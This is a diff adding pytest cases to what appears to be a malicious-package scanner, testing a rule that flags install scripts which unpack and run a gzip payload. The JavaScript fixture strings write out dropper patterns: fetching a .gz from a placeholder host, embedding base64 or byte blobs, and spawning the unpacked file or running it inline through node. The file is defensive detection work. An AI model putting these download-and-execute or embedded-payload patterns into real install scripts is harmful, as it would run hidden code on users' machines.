@@ -393,3 +393,81 @@ def test_unit_written_by_a_remote_command_is_not_persistence(tmp_path: Path, bod
 ])
 def test_unit_written_on_this_machine_stays_flagged(tmp_path: Path, body: str):
     assert _PERSIST in _ids(_write(tmp_path, {"deploy.js": body + _ENABLE}))
+
+
+# --- ST-OBF-DECODE-SPAWN: a downloaded .gz program unpacked and run as the program ---------
+
+_SPAWN = "ST-OBF-DECODE-SPAWN"
+_GET = (
+    "async function get(name) {\n"
+    "  const response = await fetch(`https://downloads.fixture.invalid/${name}`);\n"
+    "  return Buffer.from(await response.arrayBuffer());\n"
+    "}\n"
+)
+_UNPACK_AND_RUN = (
+    "fs.writeFileSync(target, zlib.gunzipSync(binary), { mode: 0o755 });\n"
+    'spawnSync(target, ["--version"]);\n'
+)
+
+
+def test_downloaded_gzip_program_is_not_a_hidden_payload():
+    report = _report(_FIXTURES / "gz_download" / "binary_installer")
+    assert _SPAWN not in {f.id for f in report.findings}
+    assert report.verdict["has_malicious_indicators"] is False
+
+
+def test_blob_carried_in_the_package_stays_flagged():
+    report = _report(_FIXTURES / "gz_download" / "embedded_blob")
+    finding = next(f for f in report.findings if f.id == _SPAWN)
+    assert {e.file for e in finding.evidence} == {"install.mjs"}
+    assert report.verdict["has_malicious_indicators"] is True
+
+
+@pytest.mark.parametrize("bound", [
+    _GET + 'const binary = await get("tool.gz");\n',
+    _GET + 'const [binary, sum] = await Promise.all([get("tool.gz"), get("tool.gz.sha256")]);\n',
+    'const res = await fetch("https://downloads.fixture.invalid/tool.gz");\n'
+    "const binary = Buffer.from(await res.arrayBuffer());\n",
+], ids=["function-result", "promise-all", "direct"])
+def test_response_body_unpacked_and_run_as_the_program(tmp_path: Path, bound: str):
+    assert _SPAWN not in _ids(_write(tmp_path, {"install.mjs": bound + _UNPACK_AND_RUN}))
+
+
+@pytest.mark.parametrize("text", [
+    # The bytes are in the package: a base64 string, a byte list.
+    'const binary = Buffer.from(BLOB, "base64");\n' + _UNPACK_AND_RUN,
+    "const binary = Buffer.from([31, 139, 8, 0]);\n" + _UNPACK_AND_RUN,
+    # A request is made, but the name holds something else or may be given something else.
+    'const res = await fetch("https://downloads.fixture.invalid/ping");\n'
+    "const binary = res.ok ? CARRIED : CARRIED;\n" + _UNPACK_AND_RUN,
+    _GET + 'let binary = await get("tool.gz");\nbinary = CARRIED;\n' + _UNPACK_AND_RUN,
+    _GET + 'let [binary] = await Promise.all([get("tool.gz")]);\n[binary] = [CARRIED];\n'
+    + _UNPACK_AND_RUN,
+    _GET + 'const [binary, sum] = await Promise.all([get("tool.gz"), carried()]);\n'
+    + _UNPACK_AND_RUN,
+    # The function has another result than the response body.
+    "async function get(name) {\n"
+    "  const response = await fetch(`https://downloads.fixture.invalid/${name}`);\n"
+    "  if (!response.ok) return CARRIED;\n"
+    "  return Buffer.from(await response.arrayBuffer());\n"
+    "}\n"
+    'const binary = await get("tool.gz");\n' + _UNPACK_AND_RUN,
+    "async function get(name) {\n"
+    "  const response = await fetch(`https://downloads.fixture.invalid/${name}`);\n"
+    "  return Buffer.from(CARRIED);\n"
+    "}\n"
+    'const binary = await get("tool.gz");\n' + _UNPACK_AND_RUN,
+    # The unpacked file is a script handed to an interpreter.
+    _GET + 'const binary = await get("stage.js.gz");\n'
+    "fs.writeFileSync(target, zlib.gunzipSync(binary));\n"
+    "spawnSync(process.execPath, [target]);\n",
+    # The unpacked text is run inline.
+    _GET + 'const binary = await get("stage.js.gz");\n'
+    'spawnSync(process.execPath, ["-e", zlib.gunzipSync(binary).toString()]);\n',
+], ids=[
+    "base64-blob", "byte-list", "chosen-value", "reassigned", "reassigned-by-pattern",
+    "mixed-promise-all", "second-return", "return-not-the-body", "handed-to-interpreter",
+    "inline-code",
+])
+def test_carried_or_interpreted_payload_stays_flagged(tmp_path: Path, text: str):
+    assert _SPAWN in _ids(_write(tmp_path, {"install.mjs": text}))
